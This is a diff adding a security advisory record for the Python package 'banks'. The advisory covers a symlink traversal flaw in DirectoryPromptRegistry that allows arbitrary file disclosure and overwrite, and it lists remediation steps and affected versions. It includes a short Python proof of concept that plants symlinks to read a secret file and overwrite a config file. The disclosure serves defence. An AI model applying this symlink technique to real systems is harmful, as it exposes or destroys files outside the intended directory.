@@ -1,0 +1,146 @@
+advisory_id: banks/PYSEC-2026-4201
+datasource_id: pypa/banks/PYSEC-2026-4201
+datasource_url: https://github.com/pypa/advisory-database/blob/main/vulns/banks/PYSEC-2026-4201.yaml
+aliases:
+  - CVE-2026-107716
+  - GHSA-556j-vv39-8rqv
+  - PYSEC-2026-4201
+summary: |
+  Banks: Symlink traversal and arbitrary file disclosure/overwrite in DirectoryPromptRegistry
+  ### Summary
+  In `banks.registries.DirectoryPromptRegistry`, prompt file paths and the index file (`index.json`) do not refuse symbolic links. When a prompt directory contains or accepts untrusted files (e.g. unpacked archives, shared repositories, or multi-tenant folders), symbolic links pointing outside the registry root can be used to disclose arbitrary files via `_scan()` / `get()` or overwrite arbitrary files via `set()` / `_save()`.
+
+  ### Details
+  Following PR #77, `DirectoryPromptRegistry` validates path resolution for prompt names. However:
+  1. `self._index_path` (`index.json`) is not checked for symbolic links. A symlink pointing to an external target (e.g. a configuration file) will be overwritten by `_save()` upon `reg.set()`, or read via `_load()`.
+  2. In `_scan()`, discovered `.jinja` files are opened and indexed without checking if `path.is_symlink()` or if the resolved path escapes the registry root. A symlink pointing to a sensitive file outside the root is read and indexed.
+  3. In `set()`, `prompt_file.write_text(...)` is called without checking if `prompt_file` is an existing symbolic link pointing outside the root.
+
+  ### Impact
+  Arbitrary file disclosure (CWE-59 / CWE-200) and arbitrary file overwrite (CWE-59) in applications where prompt directories can be influenced by untrusted users or extracted from archives.
+
+  ### Proof of Concept
+  ```python
+  import os
+  from pathlib import Path
+  from banks.registries.directory import DirectoryPromptRegistry, DEFAULT_INDEX_NAME
+  from banks.prompt import Prompt
+
+  # Disclose external file via symlink in prompt directory
+  reg_dir = Path("/tmp/registry")
+  reg_dir.mkdir(exist_ok=True)
+  secret = Path("/tmp/secret.txt")
+  secret.write_text("SECRET_API_TOKEN")
+
+  os.symlink(secret, reg_dir / "leak.0.jinja")
+  reg = DirectoryPromptRegistry(reg_dir, force_reindex=True)
+  print("Disclosed content:", reg.get(name="leak", version="0").raw)
+
+  # Overwrite external file via symlink index
+  target = Path("/tmp/target.conf")
+  target.write_text("ORIGINAL")
+  (reg_dir / DEFAULT_INDEX_NAME).unlink(missing_ok=True)
+  os.symlink(target, reg_dir / DEFAULT_INDEX_NAME)
+  reg.set(prompt=Prompt("pwn", name="test", version="1"))
+  print("Target overwritten:", target.read_text())
+  ```
+
+  ### Remediation
+  1. In `_validate_index_path()`: verify `_index_path` is not a symlink and resolves within `_path`.
+  2. In `_scan()`: reject `path.is_symlink()` and check `path.resolve().is_relative_to(root)`.
+  3. In `set()`: reject existing symbolic links before writing.
+
+  A tested fix and regression tests have been prepared and pushed to:
+  https://github.com/jankesec/banks/tree/fix-directory-registry-symlinks-and-nesting
+impacted_packages:
+  - purl: pkg:pypi/banks
+    affected_versions: vers:pypi/0.0.1|0.0.2|0.0.3|0.1.0|0.1.1|0.2.0|0.3.0|0.3.1|0.4.1|0.5.0|0.6.0|1.0.0|1.1.0|1.2.0|1.2.1|1.3.0|1.4.0|1.5.0|1.6.0|1.6.1|1.7.0|1.7.1|1.8.0|2.0.0|2.1.0|2.1.1|2.1.2|2.1.3|2.2.0|2.3.0|2.4.0|2.4.1|2.4.2|2.4.3|2.4.4|2.4.5|2.5.0
+    fixed_versions: vers:pypi/2.5.1
+    affected_packages:
+      - pkg:pypi/banks@0.0.1
+      - pkg:pypi/banks@0.0.2
+      - pkg:pypi/banks@0.0.3
+      - pkg:pypi/banks@0.1.0
+      - pkg:pypi/banks@0.1.1
+      - pkg:pypi/banks@0.2.0
+      - pkg:pypi/banks@0.3.0
+      - pkg:pypi/banks@0.3.1
+      - pkg:pypi/banks@0.4.1
+      - pkg:pypi/banks@0.5.0
+      - pkg:pypi/banks@0.6.0
+      - pkg:pypi/banks@1.0.0
+      - pkg:pypi/banks@1.1.0
+      - pkg:pypi/banks@1.2.0
+      - pkg:pypi/banks@1.2.1
+      - pkg:pypi/banks@1.3.0
+      - pkg:pypi/banks@1.4.0
+      - pkg:pypi/banks@1.5.0
+      - pkg:pypi/banks@1.6.0
+      - pkg:pypi/banks@1.6.1
+      - pkg:pypi/banks@1.7.0
+      - pkg:pypi/banks@1.7.1
+      - pkg:pypi/banks@1.8.0
+      - pkg:pypi/banks@2.0.0
+      - pkg:pypi/banks@2.1.0
+      - pkg:pypi/banks@2.1.1
+      - pkg:pypi/banks@2.1.2
+      - pkg:pypi/banks@2.1.3
+      - pkg:pypi/banks@2.2.0
+      - pkg:pypi/banks@2.3.0
+      - pkg:pypi/banks@2.4.0
+      - pkg:pypi/banks@2.4.1
+      - pkg:pypi/banks@2.4.2
+      - pkg:pypi/banks@2.4.3
+      - pkg:pypi/banks@2.4.4
+      - pkg:pypi/banks@2.4.5
+      - pkg:pypi/banks@2.5.0
+    fixed_packages:
+      - pkg:pypi/banks@2.5.1
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/masci/banks
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/masci/banks
+        commit: 23ed13e50b4e217693fa5f9c30943fac8a41582f
+        patch_text:
+    introduced_in_commits: []
+severities: []
+weaknesses: []
+references:
+  - url: https://github.com/advisories/GHSA-556j-vv39-8rqv
+    reference_type:
+    reference_id:
+  - url: https://github.com/masci/banks
+    reference_type:
+    reference_id:
+  - url: https://pypi.org/project/banks
+    reference_type:
+    reference_id:
+  - url: https://github.com/masci/banks/commit/23ed13e50b4e217693fa5f9c30943fac8a41582f
+    reference_type: other
+    reference_id: 23ed13e50b4e217693fa5f9c30943fac8a41582f
+  - url: https://github.com/masci/banks/pull/79
+    reference_type: other
+    reference_id: 79
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-107716
+    reference_type:
+    reference_id: CVE-2026-107716
+  - url: https://github.com/masci/banks/security/advisories/GHSA-556j-vv39-8rqv
+    reference_type: other
+    reference_id: GHSA-556j-vv39-8rqv
+  - url: https://github.com/masci/banks/releases/tag/v2.5.1
+    reference_type: other
+    reference_id: v2.5.1
+exploits: []
+status: Published
+date_published: '2026-10-15 10:22:54.200736+00:00'
+computed_metrics:
+  precedence: 500
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '0.0'
+  risk_score: None
